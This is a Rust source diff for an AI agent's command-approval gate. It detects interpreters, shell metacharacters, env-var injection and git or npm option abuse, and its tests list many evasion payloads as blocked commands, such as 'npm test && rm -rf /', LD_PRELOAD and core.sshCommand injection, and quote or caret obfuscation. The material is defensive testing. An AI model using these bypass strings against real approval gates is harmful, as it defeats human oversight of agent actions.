+fn arg_has_unprotected_dollar(
+    idx: usize,
+    raw_arg: &str,
+    unprotected_dollars: Option<&[bool]>,
+) -> bool {
+    unprotected_dollars
+        .and_then(|flags| flags.get(idx).copied())
+        .unwrap_or_else(|| raw_arg.contains('$'))
+}
+
+fn is_forbidden_pkg_or_git_tokens(w1: &str, tokens: &[String]) -> bool {
+    is_forbidden_pkg_or_git_tokens_with_meta(w1, tokens, None)
+}
+
+fn is_forbidden_pkg_or_git_tokens_with_meta(
+    w1: &str,
+    tokens: &[String],
+    unprotected_dollars: Option<&[bool]>,
+) -> bool {
+    if matches!(w1, "npm" | "pnpm" | "yarn" | "bun") {
+        if tokens.len() < 2 {
+            return false;
+        }
+        for (idx, raw_arg) in tokens.iter().enumerate().skip(1) {
+            if arg_has_unprotected_dollar(idx, raw_arg, unprotected_dollars) {
+                return true;
+            }
+            let norm = strip_token_quotes(raw_arg)
+                .replace(['\\', '^'], "")
+                .to_ascii_lowercase();
+            if matches!(
+                norm.as_str(),
+                "run" | "run-script" | "exec" | "x" | "dlx" | "explore" | "eval"
+            ) || norm.starts_with("--script-shell")
+                || norm.starts_with("--shell")
+                || norm.starts_with("--userconfig")
+                || norm.starts_with("--user-config")
+                || norm.starts_with("--globalconfig")
+                || norm.starts_with("--global-config")
+                || norm.starts_with("--onload-script")
+                || norm == "-c"
+                || norm.starts_with("-c=")
+                || norm == "--prefix"
+                || norm.starts_with("--prefix=")
+                || norm == "--cwd"
+                || norm.starts_with("--cwd=")
+                || norm == "--dir"
+                || norm.starts_with("--dir=")
+            {
+                return true;
+            }
+        }
+        let raw_sub = &tokens[1];
+        if raw_sub.contains('\\') || raw_sub.contains('^') {
+            return true;
+        }
+        let sub = strip_token_quotes(raw_sub).to_ascii_lowercase();
+        if tokens.len() == 2 && matches!(sub.as_str(), "--version" | "-v") {
+            return false;
+        }
+        if sub.starts_with('-') {
+            return true;
+        }
+        if !matches!(
+            sub.as_str(),
+            "test" | "install" | "ci" | "audit" | "list" | "ls" | "outdated" | "why" | "info"
+                | "view"
+        ) {
+            return true;
+        }
+        return false;
+    }
+
+    if w1 == "git" {
+        if tokens.len() < 2 {
+            return false;
+        }
+        let raw_sub = &tokens[1];
+        if raw_sub.contains('\\') || raw_sub.contains('^') {
+            return true;
+        }
+        let sub = strip_token_quotes(raw_sub).to_ascii_lowercase();
+        if tokens.len() == 2 && matches!(sub.as_str(), "--version" | "-v") {
+            return false;
+        }
+        if sub.starts_with('-') {
+            return true;
+        }
+        if !matches!(
+            sub.as_str(),
+            "status"
+                | "diff"
+                | "log"
+                | "branch"
+                | "show"
+                | "rev-parse"
+                | "describe"
+                | "shortlog"
+                | "blame"
+                | "grep"
+                | "ls-files"
+                | "ls-tree"
+                | "cat-file"
+                | "add"
+                | "commit"
+                | "switch"
+                | "restore"
+                | "stash"
+                | "tag"
+                | "remote"
+        ) {
+            return true;
+        }
+        let mut tag_has_msg = false;
+        let mut tag_wants_editor = false;
+        for (idx, raw_arg) in tokens.iter().enumerate().skip(1) {
+            if arg_has_unprotected_dollar(idx, raw_arg, unprotected_dollars) {
+                return true;
+            }
+            let raw_clean = strip_token_quotes(raw_arg).replace(['\\', '^'], "");
+            let norm = raw_clean.to_ascii_lowercase();
+            if sub == "grep"
+                && ((raw_clean.starts_with('-')
+                    && !raw_clean.starts_with("--")
+                    && raw_clean.contains('O'))
+                    || norm.starts_with("--op"))
+            {
+                return true;
+            }
+            if matches!(
+                norm.as_str(),
+                "-c"
+                    | "--config-env"
+                    | "--exec-path"
+                    | "--git-dir"
+                    | "--work-tree"
+                    | "--no-pager"
+                    | "--upload-pack"
+                    | "--receive-pack"
+                    | "--ext-diff"
+                    | "exec"
+                    | "daemon"
+                    | "upload-pack"
+                    | "receive-pack"
+                    | "filter-branch"
+                    | "hook"
+            ) || norm.starts_with("-c=")
+                || norm.starts_with("--config-env=")
+                || norm.starts_with("--exec-path=")
+                || norm.starts_with("--git-dir=")
+                || norm.starts_with("--work-tree=")
+                || norm.starts_with("--upload-pack=")
+                || norm.starts_with("--receive-pack=")
+                || norm.starts_with("--outpu")
+                || norm.starts_with("--ed")
+                || (matches!(sub.as_str(), "branch" | "tag") && norm.starts_with("--e"))
+                || norm.starts_with("--ext-d")
+            {
+                return true;
+            }
+            if sub == "tag" && idx >= 2 {
+                let is_short = raw_clean.starts_with('-') && !raw_clean.starts_with("--");
+                if is_short && raw_clean[1..].contains('e') {
+                    return true;
+                }
+                if norm.starts_with("--message=")
+                    || norm.starts_with("--file=")
+                    || ((norm == "--message" || norm == "--file")
+                        && tokens.get(idx + 1).is_some())
+                {
+                    tag_has_msg = true;
+                } else if is_short {
+                    let flags = &raw_clean[1..];
+                    if flags.contains('m') || flags.contains('F') {
+                        let ends_with_val_flag =
+                            flags.ends_with('m') || flags.ends_with('F');
+                        if !ends_with_val_flag || tokens.get(idx + 1).is_some() {
+                            tag_has_msg = true;
+                        }
+                    }
+                    if flags.contains('a') || flags.contains('s') || flags.contains('u') {
+                        tag_wants_editor = true;
+                    }
+                }
+                if norm.starts_with("--a")
+                    || norm.starts_with("--si")
+                    || norm.starts_with("--lo")
+                {
+                    tag_wants_editor = true;
+                }
+            }
+        }
+        if sub == "tag" && tag_wants_editor && !tag_has_msg {
+            return true;
+        }
+    }
+
+    false
+}
+
+fn is_segment_high_risk(seg: &str) -> bool {
+    if has_unquoted_shell_meta(seg) {
+        return true;
+    }
+    let parsed = split_command_tokens_quote_aware(seg);
+    if parsed.has_unclosed_quote {
+        return true;
+    }
+    let Some(first_raw) = parsed.tokens.first() else {
+        return false;
+    };
+    if first_raw.contains('"') || first_raw.contains('\'') {
+        return true;
+    }
+    if first_raw.starts_with('.')
+        && (first_raw.contains('(') || parsed.first_token_quote_switches > 0)
+    {
+        return true;
+    }
+    if first_raw.chars().any(char::is_whitespace) {
+        if parsed.first_token_quote_switches > 2
+            || (!first_raw.contains('/') && !first_raw.contains('\\'))
+        {
+            return true;
+        }
+        let leaf = first_raw.rsplit(['/', '\\']).next().unwrap_or(first_raw);
+        if leaf.chars().any(char::is_whitespace) {
+            return true;
+        }
+    }
+    if first_raw.contains('=')
+        || first_raw.contains('^')
+        || first_raw.contains('$')
+        || first_raw.contains("::")
+        || first_raw.starts_with('&')
+        || first_raw.starts_with('(')
+        || first_raw.starts_with('{')
+        || first_raw.starts_with('[')
+        || first_raw.starts_with('!')
+    {
+        return true;
+    }
+    if has_direct_script_extension(first_raw) {
+        return true;
+    }
+    if first_raw.contains('\\') {
+        let unescaped_all = first_raw.replace('\\', "");
+        let unescaped_leaf = first_raw
+            .rsplit('/')
+            .next()
+            .unwrap_or(first_raw)
+            .replace('\\', "");
+        if is_forbidden_program_name(&normalize_cmd_program_token(&unescaped_all))
+            || is_forbidden_program_name(&normalize_cmd_program_token(&unescaped_leaf))
+            || !is_valid_windows_path_with_backslash(first_raw)
+        {
+            return true;
+        }
+    }
+    let w1 = normalize_cmd_program_token(first_raw);
+    if is_forbidden_program_name(&w1) {
+        return true;
+    }
+    if is_file_copy_move_rename_program(&w1)
+        && parsed
+            .tokens
+            .iter()
+            .skip(1)
+            .any(|arg| is_high_risk_copy_move_arg(arg))
+    {
+        return true;
+    }
+    is_forbidden_pkg_or_git_tokens_with_meta(
+        &w1,
+        &parsed.tokens,
+        Some(&parsed.token_has_unprotected_dollar),
+    )
+}
+
+pub fn extract_safe_command_prefix(raw: &str) -> Option<String> {
+    let trimmed = raw.trim();
+    if trimmed.is_empty() || trimmed.chars().any(|c| c.is_control()) {
+        return None;
+    }
+    const FORBIDDEN_OPS: &[&str] = &[
+        "&&", "||", "|", ">", "<", ";", "$", "`", "\n", "\r", "%", "^", "(", ")", "{", "}", "[",
+        "]", "::", "&", "\"", "'", "\u{2018}", "\u{2019}", "\u{201A}", "\u{201B}", "\u{201C}",
+        "\u{201D}", "\u{201E}", "\u{201F}",
+    ];
+    if FORBIDDEN_OPS.iter().any(|op| trimmed.contains(op)) {
+        return None;
+    }
+
+    let tokens: Vec<String> = trimmed.split_whitespace().map(str::to_string).collect();
+    if tokens.len() < 2 {
+        return None;
+    }
+    let raw_w1 = &tokens[0];
+    let raw_w2 = &tokens[1];
+    if raw_w1.contains('/')
+        || raw_w1.contains('\\')
+        || raw_w1.contains(':')
+        || raw_w1.contains('=')
+        || raw_w1.starts_with('-')
+        || raw_w1.starts_with('.')
+        || raw_w2.contains('/')
+        || raw_w2.contains('\\')
+        || raw_w2.contains(':')
+        || raw_w2.contains('=')
+        || raw_w2.starts_with('-')
+        || raw_w2.starts_with('.')
+    {
+        return None;
+    }
+
+    if has_direct_script_extension(raw_w1) {
+        return None;
+    }
+    let w1 = normalize_cmd_program_token(raw_w1);
+    let w2 = raw_w2.to_ascii_lowercase();
+    if w1.is_empty() || w2.is_empty() {
+        return None;
+    }
+    if is_forbidden_program_name(&w1)
+        || is_file_copy_move_rename_program(&w1)
+        || is_forbidden_pkg_or_git_tokens(&w1, &tokens)
+    {
+        return None;
+    }
+    Some(format!("{} {}", w1, w2))
+}
+
+pub fn extract_safe_command_prefix_from_facts(facts: &VerifiedApprovalFacts) -> Option<String> {
+    facts
+        .raw_command
+        .as_deref()
+        .and_then(extract_safe_command_prefix)
+}
+
+fn is_interpreter_or_high_risk_launcher(req: &ApprovalRequest) -> bool {
+    if !matches!(req.kind, ApprovalKind::Command(_)) {
+        return false;
+    }
+    let cmd = req
+        .verified_facts
+        .raw_command
+        .as_deref()
+        .or(req.editable_command.as_deref())
+        .unwrap_or(&req.detail);
+    let trimmed = cmd.trim();
+    if trimmed.is_empty() {
+        return false;
+    }
+    if trimmed.contains("$(")
+        || trimmed.contains('`')
+        || trimmed.contains("<(")
+        || trimmed.contains(">(")
+        || has_unquoted_shell_meta(trimmed)
+    {
+        return true;
+    }
+    if split_command_tokens_quote_aware(trimmed).has_unclosed_quote {
+        return true;
+    }
+    for outer_seg in trimmed.split([';', '|', '\n', '\r']) {
+        let outer_trimmed = outer_seg.trim();
+        if outer_trimmed.is_empty() {
+            continue;
+        }
+        if outer_trimmed.starts_with('&') {
+            return true;
+        }
+        for and_seg in outer_trimmed.split("&&") {
+            let and_trimmed = and_seg.trim();
+            if and_trimmed.is_empty() {
+                continue;
+            }
+            if and_trimmed.starts_with('&') {
+                return true;
+            }
+            for seg in and_trimmed.split('&') {
+                let s = seg.trim();
+                if s.is_empty() {
+                    continue;
+                }
+                if is_segment_high_risk(s) {
+                    return true;
+                }
+            }
+        }
+    }
+    false
 }
 
 fn normalize_key_path(path: &Path) -> String {
@@ -1396,6 +2521,1459 @@ mod tests {
                 action
             );
         }
+        gate.deny_all_and_clear_passes();
+    }
+
+    #[test]
+    fn default_park_after_is_45_seconds() {
+        assert_eq!(DEFAULT_PARK_AFTER, Duration::from_secs(45));
+    }
+
+    #[test]
+    fn extract_safe_command_prefix_enforces_two_word_safe_rules() {
+        assert_eq!(
+            extract_safe_command_prefix("npm test"),
+            Some("npm test".to_string())
+        );
+        assert_eq!(
+            extract_safe_command_prefix("cargo test -j 2"),
+            Some("cargo test".to_string())
+        );
+        assert_eq!(
+            extract_safe_command_prefix("NPM.CMD test"),
+            Some("npm test".to_string())
+        );
+        assert_eq!(
+            extract_safe_command_prefix("git status"),
+            Some("git status".to_string())
+        );
+
+        for rejected in [
+            "",
+            "npm",
+            "npm run build",
+            "npm exec vitest",
+            "npx vitest",
+            "git -c core.sshCommand=x status",
+            "./npm test",
+            "C:\\tools\\npm.cmd test",
+            "powershell -c whoami",
+            "pwsh -Command ls",
+            "cmd /c dir",
+            "bash -c id",
+            "sh script.sh",
+            "python a.py",
+            "python3 -m pytest",
+            "node index.js",
+            "npm test && rm -rf /",
+            "npm test\nwhoami",
+            "npm test | cat",
+            "npm test; whoami",
+            "npm test $(id)",
+            "\"bash\" script.sh",
+            "'powershell' evil.ps1",
+            "\"python\" evil.py",
+            "\"npx\" foo",
+            "\"npm\" \"run\" build",
+            "npm \"run\" build",
+            "npm \"exec\" vitest",
+            "\"git\" \"-c\" core.sshCommand=evil status",
+            "\"C:\\Program Files\\nodejs\\node.exe\" evil.js",
+            "'\"C:\\Program Files\\nodejs\\node.exe\"' evil.js",
+        ] {
+            assert_eq!(
+                extract_safe_command_prefix(rejected),
+                None,
+                "must reject prefix extraction for: {:?}",
+                rejected
+            );
+        }
+    }
+
+    #[tokio::test]
+    async fn trusted_workspace_still_prompts_for_interpreters_and_high_risk_launchers() {
+        let gate = ApprovalGate::new_for_test(
+            Duration::from_millis(25),
+            Duration::from_secs(60),
+            Duration::from_secs(60),
+        );
+        gate.trust_workspace("ws-trust-interp");
+
+        for cmd in [
+            "python a.py",
+            "powershell -c Get-Date",
+            "node -e console.log(1)",
+            "npm run build",
+            "npx vitest",
+            "git -c core.sshCommand=x status",
+        ] {
+            let dec = gate
+                .request(
+                    ApprovalRequest {
+                        id: format!("interp-{}", cmd),
+                        workspace_id: "ws-trust-interp".into(),
+                        kind: ApprovalKind::Command(RiskLevel::Yellow),
+                        verified_facts: VerifiedApprovalFacts {
+                            raw_command: Some(cmd.to_string()),
+                            ..Default::default()
+                        },
+                        ..Default::default()
+                    },
+                    &|_| {},
+                )
+                .await;
+            assert_eq!(
+                dec,
+                ApprovalDecision::ParkedRetry,
+                "trusted workspace must NOT auto-approve {}",
+                cmd
+            );
+        }
+        gate.deny_all_and_clear_passes();
+    }
+
+    #[tokio::test]
+    async fn quoted_interpreters_and_launchers_are_detected_and_not_auto_approved_in_trusted_workspace() {
+        assert_eq!(
+            normalize_cmd_program_token("\"C:\\Program Files\\nodejs\\node.exe\""),
+            "node"
+        );
+        assert_eq!(normalize_cmd_program_token("'powershell.exe'"), "powershell");
+        assert_eq!(normalize_cmd_program_token("p\"y\"thon.exe"), "python");
+
+        let gate = ApprovalGate::new_for_test(
+            Duration::from_millis(25),
+            Duration::from_secs(60),
+            Duration::from_secs(60),
+        );
+        gate.trust_workspace("ws_trusted");
+
+        for cmd in [
+            "\"bash\" script.sh",
+            "'powershell' evil.ps1",
+            "\"python\" evil.py",
+            "\"npx\" foo",
+            "\"npm\" \"run\" build",
+            "npm \"run\" build",
+            "npm \"exec\" vitest",
+            "\"git\" \"-c\" core.sshCommand=evil status",
+            "\"C:\\Program Files\\nodejs\\node.exe\" evil.js",
+            "'\"C:\\Program Files\\nodejs\\node.exe\"' evil.js",
+            "p\"y\"thon evil.py",
+            "npm r\"u\"n build",
+        ] {
+            assert_eq!(
+                extract_safe_command_prefix(cmd),
+                None,
+                "quoted command must not yield safe prefix: {:?}",
+                cmd
+            );
+            let req = ApprovalRequest {
+                id: format!("quoted-{}", cmd),
+                workspace_id: "ws_trusted".into(),
+                kind: ApprovalKind::Command(RiskLevel::Yellow),
+                verified_facts: VerifiedApprovalFacts {
+                    raw_command: Some(cmd.to_string()),
+                    ..Default::default()
+                },
+                ..Default::default()
+            };
+            assert!(
+                is_interpreter_or_high_risk_launcher(&req),
+                "must detect quoted interpreter/launcher: {:?}",
+                cmd
+            );
+            let prompted = Arc::new(AtomicBool::new(false));
+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(req, &move |_| {
+                    prompted_flag.store(true, Ordering::SeqCst);
+                })
+                .await;
+            assert!(
+                prompted.load(Ordering::SeqCst),
+                "ws_trusted must prompt for quoted interpreter/launcher: {:?}",
+                cmd
+            );
+            assert_eq!(
+                dec,
+                ApprovalDecision::ParkedRetry,
+                "ws_trusted must NEVER auto-approve quoted interpreter/launcher: {:?}",
+                cmd
+            );
+        }
+        gate.deny_all_and_clear_passes();
+    }
+
+    #[tokio::test]
+    async fn prefix_whitelist_only_reads_verified_raw_command_and_never_accepts_edited() {
+        let gate = ApprovalGate::new_for_test(
+            Duration::from_secs(5),
+            Duration::from_secs(60),
+            Duration::from_secs(60),
+        );
+        let g1 = gate.clone();
+        // Attempt to spoof editable_command while raw_command is python
+        let d1 = gate
+            .request(
+                ApprovalRequest {
+                    id: "spoof-1".into(),
+                    workspace_id: "ws-pfx".into(),
+                    kind: ApprovalKind::Command(RiskLevel::Yellow),
+                    allow_session_grant: true,
+                    editable_command: Some("npm test".into()),
+                    verified_facts: VerifiedApprovalFacts {
+                        raw_command: Some("python evil.py".into()),
+                        ..Default::default()
+                    },
+                    ..Default::default()
+                },
+                &move |r| {
+                    assert_eq!(r.allow_similar_prefix, None);
+                    assert!(g1.resolve_with_prefix(
+                        &r.id,
+                        true,
+                        false,
+                        false,
+                        Some("npm test".into()),
+                        None
+                    ));
+                },
+            )
+            .await;
+        assert_eq!(d1, ApprovalDecision::ApprovedOnce);
+        assert!(gate.list_allowed_command_prefixes("ws-pfx").is_empty());
+
+        // User-edited command (ApprovedEdited) must NEVER enter allowed_command_prefixes
+        let g2 = gate.clone();
+        let d2 = gate
+            .request(
+                ApprovalRequest {
+                    id: "edit-2".into(),
+                    workspace_id: "ws-pfx".into(),
+                    kind: ApprovalKind::Command(RiskLevel::Yellow),
+                    allow_session_grant: true,
+                    editable_command: Some("npm test".into()),
+                    verified_facts: VerifiedApprovalFacts {
+                        raw_command: Some("npm test".into()),
+                        ..Default::default()
+                    },
+                    ..Default::default()
+                },
+                &move |r| {
+                    assert!(g2.resolve_with_prefix(
+                        &r.id,
+                        true,
+                        true,
+                        true,
+                        Some("npm test".into()),
+                        Some("cargo test".into())
+                    ));
+                },
+            )
+            .await;
+        assert_eq!(
+            d2,
+            ApprovalDecision::ApprovedEdited {
+                edited_command: "cargo test".into()
+            }
+        );
+        assert!(gate.list_allowed_command_prefixes("ws-pfx").is_empty());
+        assert!(!gate.is_workspace_trusted("ws-pfx"));
+
+        // Legitimate allow_similar_prefix on verified raw_command ("npm test") auto-approves subsequent "npm test --watch=false"
+        let g3 = gate.clone();
+        let d3 = gate
+            .request(
+                ApprovalRequest {
+                    id: "ok-3".into(),
+                    workspace_id: "ws-pfx".into(),
+                    kind: ApprovalKind::Command(RiskLevel::Yellow),
+                    allow_session_grant: true,
+                    verified_facts: VerifiedApprovalFacts {
+                        raw_command: Some("npm test".into()),
+                        ..Default::default()
+                    },
+                    ..Default::default()
+                },
+                &move |r| {
+                    assert_eq!(r.allow_similar_prefix.as_deref(), Some("npm test"));
+                    assert!(g3.resolve_with_prefix(
+                        &r.id,
+                        true,
+                        false,
+                        false,
+                        Some("npm test".into()),
+                        None
+                    ));
+                },
+            )
+            .await;
+        assert!(matches!(d3, ApprovalDecision::ApprovedSession { .. }));
+        assert_eq!(
+            gate.list_allowed_command_prefixes("ws-pfx"),
+            vec!["npm test"]
+        );
+
+        let d4 = gate
+            .request(
+                ApprovalRequest {
+                    id: "ok-4".into(),
+                    workspace_id: "ws-pfx".into(),
+                    kind: ApprovalKind::Command(RiskLevel::Yellow),
+                    verified_facts: VerifiedApprovalFacts {
+                        raw_command: Some("npm test --watch=false".into()),
+                        ..Default::default()
+                    },
+                    ..Default::default()
+                },
+                &|_| panic!("must auto-approve matching safe two-word prefix"),
+            )
+            .await;
+        assert!(matches!(d4, ApprovalDecision::ApprovedSession { .. }));
+
+        // Revoking prefix restores prompt
+        assert!(gate.revoke_command_prefix("ws-pfx", "npm test"));
+        assert!(gate.list_allowed_command_prefixes("ws-pfx").is_empty());
+    }
+
+    #[tokio::test]
+    async fn oauth_pairing_and_window_screenshot_are_hard_redlines_skipping_one_time_passes_and_trust() {
+        let gate = ApprovalGate::new_for_test(
+            Duration::from_millis(25),
+            Duration::from_secs(60),
+            Duration::from_secs(60),
+        );
+        gate.trust_workspace("ws-hr");
+
+        let fp = ApprovalFingerprint {
+            workspace_id: "ws-hr".into(),
+            tool_name: "oauth".into(),
+            canonical_args_hash: "h".into(),
+        };
+
+        // OAuthPairing must NEVER park (returns Denied on timeout and pending_count == 0)
+        let d_oauth = gate
+            .request(
+                ApprovalRequest {
+                    id: "oauth-1".into(),
+                    workspace_id: "ws-hr".into(),
+                    kind: ApprovalKind::OAuthPairing,
+                    fingerprint: Some(fp.clone()),
+                    allow_session_grant: true,
+                    ..Default::default()
+                },
+                &|req| {
+                    assert!(req.fingerprint.is_none());
+                    assert!(!req.allow_session_grant);
+                    assert!(ApprovalGate::is_hard_redline_request(req));
+                },
+            )
+            .await;
+        assert_eq!(d_oauth, ApprovalDecision::Denied);
+        assert_eq!(gate.pending_count(), 0);
+
+        // WindowScreenshot is also a hard redline even in trusted workspace
+        let d_shot = gate
+            .request(
+                ApprovalRequest {
+                    id: "shot-1".into(),
+                    workspace_id: "ws-hr".into(),
+                    kind: ApprovalKind::WindowScreenshot,
+                    fingerprint: Some(fp),
+                    allow_session_grant: true,
+                    ..Default::default()
+                },
+                &|req| {
+                    assert!(req.fingerprint.is_none());
+                    assert!(!req.allow_session_grant);
+                    assert!(ApprovalGate::is_hard_redline_request(req));
+                },
+            )
+            .await;
+        assert_eq!(d_shot, ApprovalDecision::ParkedRetry);
+        assert_eq!(gate.pending_count(), 1);
+        assert_eq!(gate.deny_pending_for_workspace("ws-hr"), 1);
+        assert_eq!(gate.pending_count(), 0);
+    }
+
+    #[tokio::test]
+    async fn sync_workspace_policies_reloads_trust_and_prefixes_after_kill_switch_release() {
+        let gate = ApprovalGate::new_for_test(
+            Duration::from_millis(25),
+            Duration::from_secs(60),
+            Duration::from_secs(60),
+        );
+        let mut policies = HashMap::new();
+        policies.insert(
+            "ws-sync".to_string(),
+            crate::config::WorkspaceSafetyPolicy {
+                read_only: false,
+                auto_approve_readonly_cmds: true,
+                auto_approve_normal_writes: true,
+                trusted_auto_approve: true,
+                first_connected_announced: false,
+                allowed_command_prefixes: vec!["npm test".into(), "python evil.py".into()],
+            },
+        );
+        gate.sync_workspace_policies(&policies);
+        assert!(gate.is_workspace_trusted("ws-sync"));
+        assert_eq!(
+            gate.list_allowed_command_prefixes("ws-sync"),
+            vec!["npm test"]
+        );
+
+        gate.trigger_kill_switch();
+        assert!(!gate.is_workspace_trusted("ws-sync"));
+        assert!(gate.list_allowed_command_prefixes("ws-sync").is_empty());
+
+        gate.release_kill_switch();
+        gate.sync_workspace_policies(&policies);
+        assert!(gate.is_workspace_trusted("ws-sync"));
+        assert_eq!(
+            gate.list_allowed_command_prefixes("ws-sync"),
+            vec!["npm test"]
+        );
+    }
+
+    #[tokio::test]
+    async fn fail_closed_blocks_all_bypass_vectors_and_preserves_safe_commands() {
+        let gate = ApprovalGate::new_for_test(
+            Duration::from_millis(25),
+            Duration::from_secs(60),
+            Duration::from_secs(60),
+        );
+        gate.trust_workspace("ws_trusted");
+
+        let blocked_cmds = [
+            // 1. Package manager value-taking options & npx variants
+            "npm --prefix foo \"exec\" bar",
+            "npm --workspace foo \"run\" build",
+            "pnpm --filter foo \"exec\" bar",
+            "yarn --cwd foo \"run\" build",
+            "npm --prefix foo test",
+            "pnpm -C foo exec bar",
+            "yarn --cwd foo dlx bar",
+            "npx vitest",
+            "npx --yes cowsay hi",
+            "\"npx\" foo",
+            "n\\px foo",
+            // 2. git leading / high-risk options
+            "git --no-pager -c core.sshCommand=evil status",
+            "git -C repo -c core.sshCommand=evil status",
+            "git --git-dir=.git exec evil",
+            "git --work-tree=. status",
+            "git --exec-path=/tmp status",
+            "git --config-env=GIT_SSH=SSH status",
+            "git config core.sshCommand evil",
+            // 3. Env var prefix
+            "FOO=bar python evil.py",
+            "A=1 B=2 node x.js",
+            "NODE_OPTIONS=--require=./evil.js npm test",
+            "LD_PRELOAD=/tmp/evil.so cargo test",
+            // 4. Shell dot-source / call operator / meta-launchers
+            ". ./evil.ps1",
+            ". evil.sh",
+            "source ./evil.sh",
+            "& \"C:\\Program Files\\nodejs\\node.exe\" x.js",
+            "& ./evil.ps1",
+            "call evil.bat",
+            "eval \"whoami\"",
+            "exec bash",
+            "env python evil.py",
+            "xargs rm",
+            "sudo id",
+            "doas id",
+            "nohup python evil.py",
+            "timeout 5 bash",
+            "nice python evil.py",
+            "stdbuf -o0 bash",
+            "command python evil.py",
+            "builtin eval id",
+            // 5. Backslash / caret escapes
+            "p\\ython evil.py",
+            "b\\ash -c id",
+            "n\\pm r\\un build",
+            "g\\it -c core.sshCommand=evil status",
+            "p^ython evil.py",
+            "npm r^un build",
+            // 6. Unclosed / nested / mixed quotes
+            "'\"C:\\Program Files\\nodejs\\node.exe\" evil.js'",
+            "'\"C:\\\\Program Files\\\\nodejs\\\\node.exe\" evil.js'",
+            "\"bash evil.sh",
+            "'python evil.py",
+            "\"\"python\" evil.py\"",
+            "\"node evil.js",
+            "\"powershell evil.ps1",
+            "\"C:\\Program Files\\Git\\bin\\git.exe -c core.sshCommand=evil status\"",
+            // 7. Chained / mixed vectors
+            "git status && FOO=bar python evil.py",
+            "npm test; p\\ython evil.py",
+            "./evil.ps1",
+            "evil.bat",
+        ];
+
+        for cmd in blocked_cmds {
+            assert_eq!(
+                extract_safe_command_prefix(cmd),
+                None,
+                "must NOT extract safe prefix for bypass payload: {:?}",
+                cmd
+            );
+            let req = ApprovalRequest {
+                id: format!("bypass-{}", cmd),
+                workspace_id: "ws_trusted".into(),
+                kind: ApprovalKind::Command(RiskLevel::Yellow),
+                verified_facts: VerifiedApprovalFacts {
+                    raw_command: Some(cmd.to_string()),
+                    ..Default::default()
+                },
+                ..Default::default()
+            };
+            assert!(
+                is_interpreter_or_high_risk_launcher(&req),
+                "is_interpreter_or_high_risk_launcher must return true for: {:?}",
+                cmd
+            );
+            let prompted = Arc::new(AtomicBool::new(false));
+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(req, &move |_| {
+                    prompted_flag.store(true, Ordering::SeqCst);
+                })
+                .await;
+            assert!(
+                prompted.load(Ordering::SeqCst),
+                "ws_trusted MUST prompt for bypass payload: {:?}",
+                cmd
+            );
+            assert_eq!(
+                dec,
+                ApprovalDecision::ParkedRetry,
+                "ws_trusted MUST NOT auto-approve bypass payload: {:?}",
+                cmd
+            );
+        }
+
+        let allowed_cmds = [
+            "npm test",
+            "npm test --watch=false",
+            "npm --version",
+            "cargo test -j 2",
+            "git status",
+            "git diff",
+            "git log -n 5",
+            "git branch",
+            "git show HEAD",
+            "git show HEAD^",
+            "\"C:\\Program Files\\Git\\bin\\git.exe\" status",
+        ];
+        for cmd in allowed_cmds {
+            let req = ApprovalRequest {
+                id: format!("safe-{}", cmd),
+                workspace_id: "ws_trusted".into(),
+                kind: ApprovalKind::Command(RiskLevel::Yellow),
+                verified_facts: VerifiedApprovalFacts {
+                    raw_command: Some(cmd.to_string()),
+                    ..Default::default()
+                },
+                ..Default::default()
+            };
+            assert!(
+                !is_interpreter_or_high_risk_launcher(&req),
+                "safe command must NOT be blocked: {:?}",
+                cmd
+            );
+            let prompted = Arc::new(AtomicBool::new(false));
+            let prompted_flag = Arc::clone(&prompted);
+            let dec = gate
+                .request(req, &move |_| {
+                    prompted_flag.store(true, Ordering::SeqCst);
+                })
+                .await;
+            assert!(
+                !prompted.load(Ordering::SeqCst),
+                "ws_trusted must auto-approve safe command without prompting: {:?}",
+                cmd
+            );
+            assert!(
+                matches!(dec, ApprovalDecision::ApprovedSession { .. }),
+                "ws_trusted must return ApprovedSession for safe command {:?}, got {:?}",
+                cmd,
+                dec
+            );
+        }
+
+        gate.deny_all_and_clear_passes();
+    }
+
+    #[tokio::test]
+    async fn r4_fail_closed_blocks_grouping_dollar_dotsource_launchers_and_git_grep_o() {
+        let gate = ApprovalGate::new_for_test(
+            Duration::from_millis(25),
+            Duration::from_secs(60),
+            Duration::from_secs(60),
+        );
+        gate.trust_workspace("ws_trusted");
+
+        let r4_blocked_cmds = [
+            // 1. Unquoted subshells / grouping / control flow
+            "(python evil.py)",
+            "( bash -c id )",
+            "(bash -c id)",
+            "(powershell -c whoami)",
+            "(npm --prefix foo exec bar)",
+            "@(python evil.py)",
+            "git status && (python evil.py)",
+            "git status (python evil.py)",
+            "{ python evil.py; }",
+            "{python evil.py}",
+            "if true; then python evil.py; fi",
+            "for i in 1; do python evil.py; done",
+            "if (1) { python evil.py }",
+            // 2. Mid-word $ expansion & .NET static call
+            "p${x}ython evil.py",
+            "b${x}ash -c id",
+            "n${x}pm run build",
+            "g${x}it -c core.sshCommand=evil status",
+            "[System.Diagnostics.Process]::Start('python','evil.py')",
+            // 3. PowerShell spaceless dot-source / dot-syntax
+            ".'python' evil.py",
+            ".\"python\" evil.py",
+            ".('python') evil.py",
+            ".(python evil.py)",
+            ".(cmd /c echo x)",
+            // 4. Omitted launchers & shell keywords
+            "wsl python3 evil.py",
+            "wsl bash -c id",
+            "time python evil.py",
+            "! python evil.py",
+            "ssh user@host evil",
+            "strace -f python evil.py",
+            "ltrace python evil.py",
+            "watch -n 1 id",
+            "setsid python evil.py",
+            "ionice -c 3 python evil.py",
+            "taskset -c 0 python evil.py",
+            "add-type -TypeDefinition X",
+            "start-job -ScriptBlock evil",
+            "foreach-object evil",
+            "coproc bash -c id",
+            // 5. git grep -O / --open-files-in-pager
+            "git grep -O \"python evil.py\" main",
+            "git grep --open-files-in-pager=\"python evil.py\" main",
+            "git grep --open-files-in-pager main",
+            "git grep -Ovim main",
+        ];
+
+        for cmd in r4_blocked_cmds {
+            assert_eq!(
+                extract_safe_command_prefix(cmd),
+                None,
+                "R4 must NOT extract safe prefix for: {:?}",
+                cmd
+            );
+            let req = ApprovalRequest {
+                id: format!("r4-bypass-{}", cmd),
+                workspace_id: "ws_trusted".into(),
+                kind: ApprovalKind::Command(RiskLevel::Yellow),
+                verified_facts: VerifiedApprovalFacts {
+                    raw_command: Some(cmd.to_string()),
+                    ..Default::default()
+                },
+                ..Default::default()
+            };
+            assert!(
+                is_interpreter_or_high_risk_launcher(&req),
+                "R4 must detect high-risk launcher/syntax: {:?}",
+                cmd
+            );
+            let prompted = Arc::new(AtomicBool::new(false));
